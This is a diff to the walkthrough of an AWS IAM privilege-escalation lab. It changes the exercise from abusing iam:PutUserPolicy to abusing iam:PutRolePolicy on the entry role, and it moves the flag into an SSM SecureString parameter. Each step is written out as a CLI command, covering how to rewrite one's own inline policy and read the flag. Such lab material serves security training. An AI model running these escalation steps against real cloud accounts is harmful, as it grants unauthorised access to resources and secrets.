@@ -2,11 +2,11 @@
 
 ## Lab Objective
 
-Learn how to identify and exploit the `iam:PutUserPolicy` permission to escalate privileges and retrieve a flag stored as an IAM role tag.
+Learn how to identify and exploit self-policy modification to escalate privileges and retrieve a flag stored as an SSM SecureString parameter.
 
 ## Scenario
 
-You have been provided with access to an entry role with limited permissions. Your goal is to use the `iam:PutUserPolicy` permission to escalate your privileges and access the flag.
+You have been provided with access to an entry role with limited permissions. Your goal is to use the `iam:PutRolePolicy` permission on that role to escalate your privileges and access the flag.
 
 ## Prerequisites
 
@@ -22,7 +22,7 @@ Assume the lab entry role using the role ARN provided by the lab deployment:
 
 ```bash
 # Replace with your specific role ARN from the deployment output
-ROLE_ARN="arn:aws:iam::ACCOUNT_ID:role/specter-lab-putuserpolicy-entry"
+ROLE_ARN="arn:aws:iam::ACCOUNT_ID:role/aws-lab-putuserpolicy-entry"
 
 # Assume the role and get temporary credentials
 CREDS=$(aws sts assume-role --role-arn "$ROLE_ARN" --role-session-name lab-session --query 'Credentials.[AccessKeyId,SecretAccessKey,SessionToken]' --output text)
@@ -45,7 +45,7 @@ Expected output:
 {
   "UserId": "AROA...:lab-session",
   "Account": "123456789012",
-  "Arn": "arn:aws:sts::123456789012:assumed-role/specter-lab-putuserpolicy-entry/lab-session"
+  "Arn": "arn:aws:sts::123456789012:assumed-role/aws-lab-putuserpolicy-entry/lab-session"
 }
 ```
 
@@ -70,7 +70,7 @@ Expected output:
 ```json
 {
     "PolicyNames": [
-        "specter-lab-putuserpolicy-entry-policy"
+        "aws-lab-putuserpolicy-entry-policy"
     ]
 }
 ```
@@ -80,7 +80,7 @@ Expected output:
 Get the current inline policy document:
 
 ```bash
-aws iam get-role-policy --role-name $ROLE_NAME --policy-name specter-lab-putuserpolicy-entry-policy | jq
+aws iam get-role-policy --role-name $ROLE_NAME --policy-name aws-lab-putuserpolicy-entry-policy | jq
 ```
 
 You should see the policy document showing:
@@ -102,26 +102,26 @@ You should see the policy document showing:
     {
       "Sid": "EscalationVector",
       "Effect": "Allow",
-      "Action": ["iam:PutUserPolicy"],
-      "Resource": "arn:aws:iam::ACCOUNT_ID:user/${aws:username}"
+      "Action": ["iam:PutRolePolicy"],
+      "Resource": "arn:aws:iam::ACCOUNT_ID:role/aws-lab-putuserpolicy-entry"
     }
   ]
 }
 ```
 
-**Key Finding**: You have `iam:PutUserPolicy` permission on your own user account!
+**Key Finding**: You have `iam:PutRolePolicy` permission on your own entry role!
 
 ### Step 4: Try to Access the Flag (Will Fail)
 
 First, try to access the flag with your current permissions:
 
 ```bash
-aws iam get-role --role-name specter-lab-putuserpolicy-flag-holder --query 'Role.Tags[?Key==`flag`].Value' | jq
+aws ssm get-parameter --name /aws-labs/aws-lab/putuserpolicy/flag --with-decryption | jq
 ```
 
 Expected error:
 ```
-An error occurred (AccessDenied) when calling the GetRole operation: User: ... is not authorized to perform: iam:GetRole
+An error occurred (AccessDenied) when calling the GetParameter operation
 ```
 
 This confirms you don't currently have access to the flag.
@@ -150,18 +150,20 @@ Create a new policy document called `escalated-policy.json` that grants you elev
     {
       "Sid": "EscalationVector",
       "Effect": "Allow",
-      "Action": ["iam:PutUserPolicy"],
-      "Resource": "arn:aws:iam::*:user/${aws:username}"
+      "Action": ["iam:PutRolePolicy"],
+      "Resource": "arn:aws:iam::*:role/aws-lab-putuserpolicy-entry"
     },
     {
-      "Sid": "ReadFlagFromRoleTags",
+      "Sid": "ReadFlagFromParameterStore",
       "Effect": "Allow",
       "Action": [
-        "iam:GetRole",
-        "iam:ListRoleTags",
-        "iam:ListRoles"
+        "ssm:GetParameter",
+        "kms:Decrypt"
       ],
-      "Resource": "*"
+      "Resource": [
+        "arn:aws:ssm:us-east-1:ACCOUNT_ID:parameter/aws-labs/aws-lab/putuserpolicy/flag",
+        "arn:aws:kms:us-east-1:ACCOUNT_ID:alias/aws/ssm"
+      ]
     }
   ]
 }
@@ -169,10 +171,10 @@ Create a new policy document called `escalated-policy.json` that grants you elev
 
 ### Step 6: Apply the Escalated Policy
 
-Use `iam:PutUserPolicy` to update your inline policy with escalated permissions:
+Use `iam:PutRolePolicy` to update your inline policy with escalated permissions:
 
 ```bash
-aws iam put-user-policy --user-name $USER_NAME   --policy-name specter-lab-putuserpolicy-initial   --policy-document file://escalated-policy.json
+aws iam put-role-policy --role-name $ROLE_NAME --policy-name aws-lab-putuserpolicy-initial --policy-document file://escalated-policy.json
 ```
 
 Expected output: (no output means success)
@@ -182,7 +184,7 @@ Expected output: (no output means success)
 Check that the policy has been updated:
 
 ```bash
-aws iam get-user-policy --user-name $USER_NAME --policy-name specter-lab-putuserpolicy-initial | jq
+aws iam get-role-policy --role-name $ROLE_NAME --policy-name aws-lab-putuserpolicy-initial | jq
 ```
 
 You should see the new policy document with the elevated permissions.
@@ -194,7 +196,7 @@ You should see the new policy document with the elevated permissions.
 Now that you have escalated privileges, retrieve the flag:
 
 ```bash
-aws iam get-role --role-name specter-lab-putuserpolicy-flag-holder --query 'Role.Tags[?Key==`flag`].Value' | jq
+aws ssm get-parameter --name /aws-labs/aws-lab/putuserpolicy/flag --with-decryption --query 'Parameter.Value' --output text
 ```
 
 Expected output:
@@ -216,20 +218,20 @@ SPECTER:put_us3r_p0l1cy_3sc4l4t10n
 ```
 Entry Role (limited permissions)
     |
-    | iam:PutUserPolicy on target user
+    | iam:PutRolePolicy on entry role
     |
-Updated User Inline Policy (elevated permissions)
+Updated Role Inline Policy (elevated permissions)
     |
-    | Use updated user credentials
+    | Use updated role credentials
     |
-    | iam:GetRole on flag holder
+    | ssm:GetParameter on lab flag
     |
 Flag Retrieved!
 ```
 
 ## Additional Resources
 
-- [AWS IAM PutUserPolicy](https://docs.aws.amazon.com/IAM/latest/APIReference/API_PutUserPolicy.html)
+- [AWS IAM PutRolePolicy](https://docs.aws.amazon.com/IAM/latest/APIReference/API_PutRolePolicy.html)
 - [IAM Inline vs Managed Policies](https://docs.aws.amazon.com/IAM/latest/UserGuide/access_policies_managed-vs-inline.html)
 - [Permission Boundaries](https://docs.aws.amazon.com/IAM/latest/UserGuide/access_policies_boundaries.html)
 - [Rhino Security Labs: AWS Privilege Escalation Methods](https://rhinosecuritylabs.com/aws/aws-privilege-escalation-methods-mitigation/)
